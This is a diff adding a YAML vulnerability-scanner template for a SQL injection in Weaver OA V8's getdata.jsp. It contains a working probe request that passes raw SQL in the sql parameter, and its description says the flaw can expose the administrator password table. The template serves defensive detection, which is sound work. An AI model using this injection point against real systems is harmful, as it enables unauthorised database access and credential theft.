@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-fanwei-getdatajsp-sqli
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/js/hrm/getdata.jsp?cmd=getSelectAllId&sql=select%20%27ts7f3a9c2e8b1d4p6%27%20as%20id"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "sql 参数直接执行，探测版仅 select 字符串常量"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: '9.1'
+Fingerprint: 泛微OA
+Lang:
+  - java
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 泛微OA V8 getdata.jsp SQL注入漏洞
+    Description: |
+      泛微 OA V8 /js/hrm/getdata.jsp 在 cmd=getSelectAllId 时将 sql 参数直接执行，可任意查询数据库（官方已知可注出 HrmResourceManager 表管理员口令）。
+      判定依据：探测版仅执行 select '标记' as id（只读），响应回显标记即证明注入。
+      已知边界：修复版/接口关闭时不命中。
+    Solution: |
+      升级泛微 OA 至官方补丁版本；对 sql 参数做严格校验。
+  en:
+    Name: Weaver OA V8 getdata.jsp SQL Injection
+    Description: |
+      With cmd=getSelectAllId, getdata.jsp executes the sql parameter directly, allowing arbitrary queries (known to leak admin password from HrmResourceManager). Detection: the probe selects a read-only constant and requires the marker in the response.
+      Known limits: patched or closed endpoints do not hit.
+    Solution: |
+      Apply vendor patches; strictly validate the sql parameter.
